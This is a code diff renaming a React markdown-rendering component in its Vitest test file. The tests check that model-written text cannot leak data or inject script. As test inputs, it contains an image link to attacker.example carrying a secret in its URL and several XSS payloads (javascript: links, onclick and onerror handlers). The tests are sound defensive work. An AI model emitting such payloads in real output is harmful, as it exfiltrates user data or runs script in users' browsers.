@@ -4,17 +4,17 @@
 import { cleanup, render, screen } from "@testing-library/react";
 import { afterEach, describe, expect, test } from "vitest";
 
+import { Markdown, markdownUrlTransform } from "./markdown";
 import { markdownVisuallyHiddenStyle } from "./markdown-style";
-import { ModelMarkdown, modelMarkdownUrlTransform } from "./model-markdown";
 
 afterEach(cleanup);
 
-describe("ModelMarkdown", () => {
+describe("Markdown", () => {
   test("renders no image, not even its alt text", () => {
     const { container } = render(
-      <ModelMarkdown>
+      <Markdown>
         {"Before ![leak](https://attacker.example/a.png?d=secret) after"}
-      </ModelMarkdown>,
+      </Markdown>,
     );
 
     expect(container.querySelector("img")).toBeNull();
@@ -23,11 +23,11 @@ describe("ModelMarkdown", () => {
 
   test("keeps https, http and mailto link URLs", () => {
     render(
-      <ModelMarkdown>
+      <Markdown>
         {
           "[docs](https://hash.ai/docs) [plain](http://example.com/a) [mail](mailto:help@hash.ai)"
         }
-      </ModelMarkdown>,
+      </Markdown>,
     );
 
     expect(
@@ -43,7 +43,7 @@ describe("ModelMarkdown", () => {
 
   test("draws a link with a dropped URL as its text, with no link element", () => {
     const { container } = render(
-      <ModelMarkdown>{"[click](javascript:alert(1))"}</ModelMarkdown>,
+      <Markdown>{"[click](javascript:alert(1))"}</Markdown>,
     );
 
     expect(container.textContent).toBe("click");
@@ -55,11 +55,11 @@ describe("ModelMarkdown", () => {
 
   test("links bare web addresses and emails, and leaves other schemes as text", () => {
     const { container } = render(
-      <ModelMarkdown>
+      <Markdown>
         {
           "See www.hash.ai or help@hash.ai, not javascript:alert(1) or data:text/html,hi"
         }
-      </ModelMarkdown>,
+      </Markdown>,
     );
 
     expect(
@@ -81,14 +81,14 @@ describe("ModelMarkdown", () => {
     "#heading",
     "",
   ])("drops the URL %j", (url) => {
-    expect(modelMarkdownUrlTransform(url)).toBe("");
+    expect(markdownUrlTransform(url)).toBe("");
   });
 
   test("keeps ordinary markdown structure", () => {
     const { container } = render(
-      <ModelMarkdown>
+      <Markdown>
         {"# Title\n\n**Bold** and `code`\n\n- one\n- two\n\n```\nblock\n```"}
-      </ModelMarkdown>,
+      </Markdown>,
     );
 
     expect(container.querySelector("h1")?.textContent).toBe("Title");
@@ -102,9 +102,9 @@ describe("ModelMarkdown", () => {
 
   test("renders emphasis, quotes and rules as their own elements", () => {
     const { container } = render(
-      <ModelMarkdown>
+      <Markdown>
         {"*soft* and **hard**\n\n> quoted\n\n---\n\n1. first"}
-      </ModelMarkdown>,
+      </Markdown>,
     );
 
     expect(container.querySelector("em")?.textContent).toBe("soft");
@@ -118,7 +118,7 @@ describe("ModelMarkdown", () => {
 
   test("renders a task list as disabled checkboxes", () => {
     const { container } = render(
-      <ModelMarkdown>{"- [ ] todo\n- [x] done"}</ModelMarkdown>,
+      <Markdown>{"- [ ] todo\n- [x] done"}</Markdown>,
     );
 
     expect(container.querySelector("ul.contains-task-list")).not.toBeNull();
@@ -131,11 +131,11 @@ describe("ModelMarkdown", () => {
 
   test("draws no element with a Tailwind class or a Streamdown control", () => {
     const { container } = render(
-      <ModelMarkdown>
+      <Markdown>
         {
           "# T\n\n**b** [l](https://hash.ai) `c`\n\n| a | b |\n| - | - |\n| 1 | 2 |\n\n```\nx\n```"
         }
-      </ModelMarkdown>,
+      </Markdown>,
     );
 
     const root = container.firstElementChild;
@@ -154,7 +154,7 @@ describe("ModelMarkdown", () => {
     ])(
       "renders %s in a settled reply as its literal text",
       (_label, markdown) => {
-        const { container } = render(<ModelMarkdown>{markdown}</ModelMarkdown>);
+        const { container } = render(<Markdown>{markdown}</Markdown>);
 
         expect(container.querySelector("strong, img")).toBeNull();
         expect(container.querySelector("a[href='']")).toBeNull();
@@ -163,9 +163,7 @@ describe("ModelMarkdown", () => {
     );
 
     test("completes an unclosed bold only while streaming", () => {
-      const { container } = render(
-        <ModelMarkdown isStreaming>{"**bold"}</ModelMarkdown>,
-      );
+      const { container } = render(<Markdown isStreaming>{"**bold"}</Markdown>);
 
       expect(container.querySelector("strong")?.textContent).toBe("bold");
       expect(container.textContent).toBe("bold");
@@ -174,7 +172,7 @@ describe("ModelMarkdown", () => {
 
   test("renders footnotes with a visually hidden label and plain-text links", () => {
     const { container } = render(
-      <ModelMarkdown>{"Claim[^1] here.\n\n[^1]: Source text."}</ModelMarkdown>,
+      <Markdown>{"Claim[^1] here.\n\n[^1]: Source text."}</Markdown>,
     );
 
     const section = container.querySelector("section[data-footnotes]");
@@ -189,7 +187,7 @@ describe("ModelMarkdown", () => {
 
   test("leaves a model-written Footnotes heading visible", () => {
     const { container } = render(
-      <ModelMarkdown>{"## Footnotes\n\nSome notes."}</ModelMarkdown>,
+      <Markdown>{"## Footnotes\n\nSome notes."}</Markdown>,
     );
 
     const heading = container.querySelector("h2");
@@ -210,7 +208,7 @@ describe("ModelMarkdown", () => {
       ["inline HTML in a paragraph", 'Hello <b onclick="alert(1)">there</b>'],
     ])("renders %s as literal text, not elements", (_label, html) => {
       const { container } = render(
-        <ModelMarkdown>{`Before\n\n${html}\n\nAfter`}</ModelMarkdown>,
+        <Markdown>{`Before\n\n${html}\n\nAfter`}</Markdown>,
       );
 
       expect(
@@ -227,9 +225,9 @@ describe("ModelMarkdown", () => {
 
     test("renders raw HTML as text while streaming too", () => {
       const { container } = render(
-        <ModelMarkdown isStreaming>
+        <Markdown isStreaming>
           {'Hi <img src=x onerror="alert(1)"> <iframe src="https://a'}
-        </ModelMarkdown>,
+        </Markdown>,
       );
 
       expect(container.querySelector("img, iframe")).toBeNull();
@@ -239,11 +237,11 @@ describe("ModelMarkdown", () => {
   describe("tables", () => {
     test("renders a settled table with its rows and cells", () => {
       const { container } = render(
-        <ModelMarkdown>
+        <Markdown>
           {
             "| Step | Owner |\n| --- | --- |\n| Intake | Clerk |\n| Review | Lead |\n\nAfter the table."
           }
-        </ModelMarkdown>,
+        </Markdown>,
       );
 
       const table = container.querySelector("table");
@@ -272,9 +270,9 @@ describe("ModelMarkdown", () => {
       "draws a half-written row as a row (streaming: %s)",
       (isStreaming) => {
         const { container } = render(
-          <ModelMarkdown isStreaming={isStreaming}>
+          <Markdown isStreaming={isStreaming}>
             {"| Step | Owner |\n| --- | --- |\n| Intake | Clerk |\n| Rev"}
-          </ModelMarkdown>,
+          </Markdown>,
         );
 
         const rows = container.querySelectorAll("tbody tr");
@@ -292,9 +290,9 @@ describe("ModelMarkdown", () => {
       "draws an unclosed fence as a code block (streaming: %s)",
       (isStreaming) => {
         const { container } = render(
-          <ModelMarkdown isStreaming={isStreaming}>
+          <Markdown isStreaming={isStreaming}>
             {"Here:\n\n```ts\nconst a = 1;\nconst b = 2;"}
-          </ModelMarkdown>,
+          </Markdown>,
         );
 
         const code = container.querySelector("pre > code");
